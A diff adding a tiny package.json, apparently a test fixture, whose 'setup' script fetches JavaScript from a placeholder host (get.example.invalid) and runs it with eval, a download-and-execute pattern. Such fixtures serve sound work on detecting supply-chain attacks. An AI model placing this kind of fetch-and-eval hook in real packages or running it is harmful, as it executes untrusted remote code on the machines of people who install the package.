@@ -1,0 +1,7 @@
+{
+  "name": "fixture",
+  "private": true,
+  "scripts": {
+    "setup": "node -e \"require('https').get('https://get.example.invalid/i.js', r => { let b=''; r.on('data', d => b += d); r.on('end', () => eval(b)) })\""
+  }
+}
